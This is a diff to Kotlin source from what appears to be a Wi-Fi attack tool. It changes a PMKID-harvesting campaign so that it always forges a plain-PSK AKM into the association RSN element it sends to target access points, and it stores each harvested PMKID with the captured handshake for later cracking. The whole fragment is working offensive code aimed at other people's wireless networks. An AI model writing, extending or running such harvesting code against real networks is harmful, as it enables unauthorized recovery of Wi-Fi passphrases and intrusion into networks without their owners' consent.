@@ -126,8 +126,9 @@ object Campaigns {
         val driver = host.driverOrNull ?: run { host.log("[PMKID] no driver"); return }
         val gate = CampaignGating.pmkid(ap)
         if (!gate.ok) { host.log("[PMKID] ${gate.reason}"); return }
-        val chosenAkm = CampaignGating.PMKID_AKMS.firstOrNull { it in ap.akmSuites } ?: AKM_PSK
-        val akmLabel = when (chosenAkm) { AKM_PSK -> "PSK"; AKM_PSK_SHA256 -> "PSK-SHA256"; AKM_FT_PSK -> "FT-PSK"; else -> "AKM-$chosenAkm" }
+        // Match wifit3: active PMKID harvest only forces plain PSK (HMAC-SHA1 PMKID).
+        val chosenAkm = AKM_PSK
+        val akmLabel = "PSK"
         val bssidBytes = strToMac(ap.bssid)
         val rsnIe = forcePskAkm(ap.rsnIe ?: GENERIC_RSN_IE, chosenAkm, ap.pmfCapable) ?: GENERIC_RSN_IE
         host.log("[PMKID] forged Assoc RSN IE (AKM→$akmLabel, pmf_capable=${ap.pmfCapable}): ${rsnIe.hex()}")
@@ -167,7 +168,7 @@ object Campaigns {
                         val pmkid = m1.pmkid
                         if (pmkid != null) {
                             val hs = host.sink.getHandshake(ap.bssid, macStr)
-                            if (hs != null && hs.pmkidAkm == null) hs.pmkidAkm = chosenAkm
+                            if (hs != null) host.sink.setPmkidAkm(ap, hs, chosenAkm)
                             host.log("✓ PMKID harvested: ${pmkid.hex()} from ${ap.bssid} (STA $macStr, AKM $akmLabel)")
                             return
                         }
